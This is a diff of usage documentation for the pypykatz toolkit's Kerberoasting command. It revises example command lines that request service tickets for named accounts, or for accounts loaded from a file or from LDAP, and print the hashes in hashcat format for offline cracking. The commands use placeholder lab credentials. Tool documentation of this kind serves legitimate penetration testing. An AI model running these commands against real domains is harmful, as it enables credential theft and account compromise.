@@ -23,8 +23,9 @@ None
 * `url` : Kerberos URL in ConnectionURL format.
 
 ## Examples
-* `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2' srv_http@test.corp`: Performs the kerberoast attack against user `srv_http@test.corp`. Output will be printed to console in hashcat format
-* `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2' -d test.corp srv_http`: Same as above but this time the username and realm was specified separately
-* `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2' -d test.corp vulnerable_users.txt`: Same as above but the target users are fetched from the `vulnerable_users.txt` file
+* `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2' -t srv_http@test.corp`: Performs the kerberoast attack against user `srv_http@test.corp`. Output will be printed to console in hashcat format
+* `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2' -d test.corp -t srv_http`: Same as above but this time the username and realm was specified separately
+* `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2' -d test.corp -t vulnerable_users.txt`: Same as above but the target users are fetched from the `vulnerable_users.txt` file
 * `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2' -e 18 srv_http@test.corp`: Same as the first command but the encryption type is changed to AES256. (just an example, dont do this)
+* `pypykatz kerberos spnroast 'kerberos+password://TEST\victim:Passw0rd!1@10.10.10.2'  -l 'ldap+ntlm-password://TEST\victim:Passw0rd!1@10.10.10.2'` : sproast against targets  loaded via LDAP
 
